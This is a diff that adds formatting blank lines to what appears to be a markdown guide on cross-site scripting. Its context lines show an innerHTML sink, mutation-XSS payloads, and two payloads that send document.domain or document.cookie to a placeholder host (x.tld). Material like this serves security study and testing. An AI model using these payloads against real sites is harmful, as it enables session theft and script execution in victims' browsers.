@@ -76,6 +76,7 @@ Cross-site scripting persists because context, parser, and framework edges are c
 - `eval`/`Function`, `new Worker` with blob URLs
 
 **Vulnerable Pattern**
+
 ```javascript
 const q = new URLSearchParams(location.search).get('q');
 results.innerHTML = `<li>${q}</li>`;
@@ -86,6 +87,7 @@ Exploit: `?q=<img src=x onerror=fetch('//x.tld/'+document.domain)>`
 ### Mutation XSS
 
 Leverage parser repairs to morph safe-looking markup into executable code (e.g., noscript, malformed tags):
+
 ```html
 <noscript><p title="</noscript><img src=x onerror=alert(1)>
 <form><button formaction=javascript:alert(1)>
@@ -94,6 +96,7 @@ Leverage parser repairs to morph safe-looking markup into executable code (e.g.,
 ### Template Injection
 
 Server or client templates evaluating expressions (AngularJS legacy, Handlebars helpers, lodash templates):
+
 ```
 {{constructor.constructor('fetch(`//x.tld?c=`+document.cookie)')()}}
 ```
